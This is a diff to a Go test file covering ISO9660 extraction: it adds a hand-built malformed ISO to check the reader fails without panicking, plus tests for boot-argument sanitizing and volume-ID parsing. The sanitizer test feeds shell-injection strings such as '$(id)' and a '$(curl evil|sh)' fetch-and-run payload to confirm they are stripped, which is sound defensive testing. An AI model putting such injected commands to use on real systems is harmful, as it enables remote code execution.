@@ -1,10 +1,11 @@
-// providers_epic13_test.go — EPIC 13 ISO-extraction edge coverage:
+// iso_extract_test.go — EPIC 13 ISO-extraction edge-case tests:
 // duplicate basenames ranked by parent dir, Rock Ridge long names on
 // real genisoimage media, PVD volume-id padding, and ambiguous
 // dirPrefix matching.
 package main
 
 import (
+	"encoding/binary"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -185,5 +186,165 @@ func TestDirMatchNormalisation(t *testing.T) {
 		if dirMatch(tc.disc, tc.prefix) {
 			t.Fatalf("dirMatch(%q,%q) should be false", tc.disc, tc.prefix)
 		}
+	}
+}
+
+// malformedISO builds a minimal ISO9660 image whose root directory
+// holds a truncated directory entry — length 10, below the 34-byte
+// fixed header the vendored reader indexes unconditionally. This is
+// the guix install-ISO failure mode: media we don't control must
+// degrade to an ordinary read error, never a panic that kills the
+// run (isoPanicGuard). Hand-built because genisoimage cannot emit
+// corrupt records.
+func malformedISO(t *testing.T) string {
+	t.Helper()
+	img := make([]byte, 22*2048)
+	sector := func(n int) []byte { return img[n*2048 : (n+1)*2048] }
+	de := func(dst []byte, id byte) {
+		dst[0] = 34
+		binary.LittleEndian.PutUint32(dst[2:6], 20)
+		binary.BigEndian.PutUint32(dst[6:10], 20)
+		binary.LittleEndian.PutUint32(dst[10:14], 2048)
+		binary.BigEndian.PutUint32(dst[14:18], 2048)
+		dst[25] = 2 // directory
+		binary.LittleEndian.PutUint16(dst[28:30], 1)
+		binary.BigEndian.PutUint16(dst[30:32], 1)
+		dst[32] = 1 // identifier length
+		dst[33] = id
+	}
+
+	// PVD at sector 16.
+	pvd := sector(16)
+	pvd[0] = 1
+	copy(pvd[1:6], "CD001")
+	pvd[6] = 1
+	binary.LittleEndian.PutUint32(pvd[80:84], 22)
+	binary.BigEndian.PutUint32(pvd[84:88], 22)
+	binary.LittleEndian.PutUint16(pvd[120:122], 1)
+	binary.BigEndian.PutUint16(pvd[122:124], 1)
+	binary.LittleEndian.PutUint16(pvd[124:126], 1)
+	binary.BigEndian.PutUint16(pvd[126:128], 1)
+	binary.LittleEndian.PutUint16(pvd[128:130], 2048)
+	binary.BigEndian.PutUint16(pvd[130:132], 2048)
+	binary.LittleEndian.PutUint32(pvd[132:136], 10)
+	binary.BigEndian.PutUint32(pvd[136:140], 10)
+	de(pvd[156:190], 0)
+
+	// Volume descriptor terminator at sector 17.
+	term := sector(17)
+	term[0] = 255
+	copy(term[1:6], "CD001")
+	term[6] = 1
+
+	// Root directory at sector 20: "." and ".." then the malformed
+	// entry — length 10 makes UnmarshalBinary slice past its data.
+	dir := sector(20)
+	de(dir[0:34], 0)
+	de(dir[34:68], 1)
+	dir[68] = 10
+
+	iso := filepath.Join(t.TempDir(), "bad.iso")
+	if err := os.WriteFile(iso, img, 0o600); err != nil {
+		t.Fatal(err)
+	}
+	return iso
+}
+
+// Every iso9660 touchpoint must degrade a malformed image to an
+// error — none may panic. extractBootfiles/listISODir/isoAppendArgs
+// are the paths provider prepare() walks on every serial install.
+func TestISO9660MalformedNoPanic(t *testing.T) {
+	iso := malformedISO(t)
+	if _, err := extractBootfiles(iso, "", t.TempDir(),
+		[]string{"anyfile"}); err == nil {
+		t.Fatal("malformed ISO must fail extraction, not succeed")
+	}
+	// listISODir degrades per-directory: the corrupt root yields an
+	// empty listing — error or empty are both honest "nothing found".
+	if names, err := listISODir(iso, ""); err == nil && len(names) != 0 {
+		t.Fatalf("malformed ISO must not yield entries: %v", names)
+	}
+	if _, ok := isoAppendArgs(iso); ok {
+		t.Fatal("malformed ISO must report no boot args")
+	}
+}
+
+// sanitizeBootArgs is the gate between an ISO's own bootloader config
+// and the conf's boot_args="..." line: kernel cmdlines never carry
+// shell metacharacters, so any field with one is dropped — including
+// mid-token $(...)/backticks the old prefix-only filter missed.
+func TestSanitizeBootArgs(t *testing.T) {
+	in := "root=live:CDLABEL=X console=ttyS0 quiet splash " +
+		"x=$(id) y=`id` z=\"q\" w='s' v=a;b p=a|b q=a&b r=a<b s=a>b " +
+		"t=a\\b u=${HOME} v2=$(curl evil|sh) ok=root=fstab"
+	got := sanitizeBootArgs(in)
+	for _, bad := range []string{"$(", "`", "\"", "'", ";", "|", "&", "<", ">", "\\", "${"} {
+		if strings.Contains(got, bad) {
+			t.Fatalf("sanitizeBootArgs kept %q in %q", bad, got)
+		}
+	}
+	for _, want := range []string{"root=live:CDLABEL=X", "console=ttyS0", "quiet", "splash", "ok=root=fstab"} {
+		if !strings.Contains(got, want) {
+			t.Fatalf("sanitizeBootArgs dropped %q from %q", want, got)
+		}
+	}
+	if sanitizeBootArgs("") != "" || sanitizeBootArgs("   ") != "" {
+		t.Fatal("empty input must yield empty")
+	}
+}
+
+// QP-ISO-005: isoVolumeID reads the PVD at sector 16 raw — corrupt
+// descriptors, wrong type bytes, missing magic and empty/blank ids
+// must all degrade to an error, never a bogus label that dracut's
+// root=live:CDLABEL= would then fail to match.
+func TestIsoVolumeIDEdges(t *testing.T) {
+	mk := func(mut func(b []byte)) string {
+		p := filepath.Join(t.TempDir(), "v.iso")
+		img := make([]byte, 17*2048)
+		pvd := img[16*2048:]
+		pvd[0] = 1
+		copy(pvd[1:6], "CD001")
+		copy(pvd[40:72], "TESTLABEL")
+		if mut != nil {
+			mut(pvd)
+		}
+		if err := os.WriteFile(p, img, 0o600); err != nil {
+			t.Fatal(err)
+		}
+		return p
+	}
+	if got, err := isoVolumeID(mk(nil)); err != nil || got != "TESTLABEL" {
+		t.Fatalf("valid PVD: %q %v", got, err)
+	}
+	// Wrong descriptor type (0xFF terminator sits at sector 17+).
+	if _, err := isoVolumeID(mk(func(b []byte) { b[0] = 0xFF })); err == nil {
+		t.Fatal("type 0xFF must fail")
+	}
+	// Bad magic.
+	if _, err := isoVolumeID(mk(func(b []byte) { copy(b[1:6], "XXXXX") })); err == nil {
+		t.Fatal("bad magic must fail")
+	}
+	// Empty / blank volume id.
+	if _, err := isoVolumeID(mk(func(b []byte) {
+		for i := 40; i < 72; i++ {
+			b[i] = ' '
+		}
+	})); err == nil {
+		t.Fatal("blank volume id must fail")
+	}
+	// Truncated file — ReadAt past EOF errors.
+	short := filepath.Join(t.TempDir(), "short.iso")
+	if err := os.WriteFile(short, make([]byte, 100), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := isoVolumeID(short); err == nil {
+		t.Fatal("truncated ISO must fail")
+	}
+	// Trailing-space-padded id still parses (real media pads with
+	// spaces/NULs — only the trimmed form is the label).
+	if got, err := isoVolumeID(mk(func(b []byte) {
+		copy(b[40:72], "PADDED                ")
+	})); err != nil || got != "PADDED" {
+		t.Fatalf("padded id: %q %v", got, err)
 	}
 }
